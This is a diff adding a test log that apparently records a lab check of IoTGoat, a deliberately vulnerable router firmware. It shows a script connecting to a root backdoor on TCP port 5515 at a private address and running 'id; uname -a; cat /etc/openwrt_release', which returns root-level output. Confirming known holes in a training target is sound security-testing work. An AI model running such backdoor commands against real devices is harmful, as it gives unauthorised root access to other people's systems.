@@ -1,0 +1,22 @@
+=== Live Dynamic Verification: TCP Root Backdoor (Port 5515) ===
+Command: python Task-G_Dynamic-Validation/test_live_backdoor.py
+Target Endpoint: 192.168.116.129:5515 (TCP)
+--------------------------------------------------------------------------------
+[*] Connecting to 192.168.116.129:5515 ...
+[+] Banner received:
+[***]Successfully Connected to IoTGoat's Backdoor[***]
+
+[*] Sending command: id; uname -a; cat /etc/openwrt_release
+[+] Command output:
+uid=0(root) gid=0(root)
+Linux IoTGoat 4.14.95 #0 SMP Wed Jan 30 12:21:02 2019 i686 GNU/Linux
+DISTRIB_ID='OpenWrt'
+DISTRIB_RELEASE='18.06.2'
+DISTRIB_REVISION='r7676-cddd7b4c77'
+DISTRIB_TARGET='x86/generic'
+DISTRIB_ARCH='i386_pentium4'
+DISTRIB_DESCRIPTION='OpenWrt 18.06.2 r7676-cddd7b4c77'
+DISTRIB_TAINTS='no-all busybox'
+
+[+] Test completed successfully!
+================================================================================
